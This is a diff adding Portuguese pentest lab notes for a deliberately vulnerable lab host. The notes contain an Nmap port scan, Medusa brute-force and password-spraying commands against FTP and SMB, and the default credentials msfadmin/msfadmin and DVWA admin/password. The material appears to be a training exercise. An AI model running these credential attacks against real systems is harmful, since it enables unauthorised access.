@@ -1,0 +1,60 @@
+scan no alvo com Nmap, foram identificadas as seguintes portas abertas:
+
+
+Nmap scan report for 192.168.56.101
+
+PORT     STATE SERVICE VERSION
+21/tcp   open  ftp     vsftpd 2.3.4
+22/tcp   open  ssh     OpenSSH 4.7p1
+23/tcp   open  telnet  Linux telnetd
+25/tcp   open  smtp    Postfix smtpd
+53/tcp   open  domain  ISC BIND
+80/tcp   open  http    Apache httpd 2.2.8
+139/tcp  open  netbios-ssn Samba smbd
+445/tcp  open  microsoft-ds Samba smbd
+3306/tcp open  mysql   MySQL 5.0.51a
+5432/tcp open  postgresql PostgreSQL DB
+
+
+Ataque Brute Force em FTP
+
+Comando: medusa -h 192.168.56.101 -u msfadmin -P passwords.txt -M ftp
+Resultado: 
+ACCOUNT FOUND: [ftp] Host: 192.168.56.101 
+User: msfadmin 
+Password: msfadmin
+
+
+Resultado de Login no DVWA
+
+URL: http://192.168.56.101/dvwa
+
+Credenciais
+Usuário: admin
+Senha: password
+
+Resultado:
+Login successful
+Welcome to Damn Vulnerable Web Application
+
+
+
+Resultado do Password Spraying em SMB
+
+
+Comando: medusa -h 192.168.56.101 -U users.txt -P passwords.txt -M smbnt
+
+Resultado:
+ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 
+User: msfadmin 
+Password: msfadmin
+
+Validando acesso- Comando "ftp 192.168.56.101"
+
+Login "
+Name: msfadmin
+Password: msfadmin"
+
+Resultado 
+230 Login successful.
+ftp>
